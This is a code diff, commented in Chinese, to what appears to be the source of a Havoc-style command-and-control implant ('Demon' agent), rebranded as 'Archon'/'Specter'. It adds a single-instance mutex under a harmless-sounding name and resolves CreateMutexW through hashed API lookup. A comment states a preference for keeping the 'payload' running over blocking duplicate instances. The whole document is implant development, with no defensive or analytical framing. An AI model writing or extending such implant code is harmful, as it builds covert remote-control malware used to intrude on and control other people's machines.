@@ -61,6 +61,40 @@ SEC_DATA BYTE      AgentConfig[] = CONFIG_BYTES;
  * 4. Enter main connecting and tasking routine
  *
  */
+/* ARC-10: 单例运行保护。
+ *
+ * 用命名互斥量而不是锁文件：内核对象在进程崩溃时自动回收，不需要人工清理。
+ * 名称带 Local\ 前缀，不同登录会话各允许一个实例；Archon 与 Specter 使用
+ * 不同名字，可以同时各跑一个。
+ *
+ * 返回 FALSE 表示已有实例，调用方必须直接退出，不能继续初始化网络。 */
+static BOOL DemonAcquireSingleton( VOID )
+{
+    static HANDLE Mutex    = NULL;
+    WCHAR         Name[ 32 ] = L"Local\\SmartLink-Archon";
+
+    if ( Mutex )
+        return TRUE;
+
+    /* 动态解析失败时不要阻断 agent：宁可允许重复运行，也不要让载荷起不来。 */
+    if ( ! Instance->Win32.CreateMutexW )
+        return TRUE;
+
+    Mutex = Instance->Win32.CreateMutexW( NULL, FALSE, Name );
+    if ( ! Mutex )
+    {
+        PRINTF( "[INIT] singleton: CreateMutexW failed (%lu)\n", NtGetLastError() )
+        return TRUE;
+    }
+
+    if ( NtGetLastError() == ERROR_ALREADY_EXISTS )
+    {
+        PRINTF( "[INIT] singleton: another Archon instance is running, exiting\n" )
+        return FALSE;
+    }
+
+    return TRUE;
+}
 VOID DemonMain( PVOID ModuleInst, PKAYN_ARGS KArgs )
 {
     INSTANCE Inst = { 0 };
@@ -70,6 +104,15 @@ VOID DemonMain( PVOID ModuleInst, PKAYN_ARGS KArgs )
 
     /* Initialize Win32 API, Load Modules and Syscalls stubs (if we specified it) */
     DemonInit( ModuleInst, KArgs );
+
+    /* ARC-10: 单例运行保护。DemonInit 之后才拿得到动态解析的 CreateMutexW，
+     * 而真正的网络连接要等 DemonRoutine -> TransportInit，所以位置仍然够早。 */
+    if ( ! DemonAcquireSingleton() )
+    {
+        if ( Instance->Win32.RtlExitUserProcess )
+            Instance->Win32.RtlExitUserProcess( 1 );
+        return;
+    }
     INIT_LOG( "DemonMain: DemonInit returned" );
 
     /* Initialize MetaData */
@@ -551,6 +594,7 @@ VOID DemonInit( PVOID ModuleInst, PKAYN_ARGS KArgs )
         Instance->Win32.Process32NextW                  = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_PROCESS32NEXTW );
         Instance->Win32.CreatePipe                      = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_CREATEPIPE );
         Instance->Win32.CreateProcessW                  = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_CREATEPROCESSW );
+        Instance->Win32.CreateMutexW                    = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_CREATEMUTEXW );
         Instance->Win32.InitializeProcThreadAttributeList = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_INITIALIZEPROCTHREADATTRIBUTELIST );
         Instance->Win32.UpdateProcThreadAttribute       = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_UPDATEPROCTHREADATTRIBUTE );
         Instance->Win32.DeleteProcThreadAttributeList   = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_DELETEPROCTHREADATTRIBUTELIST );
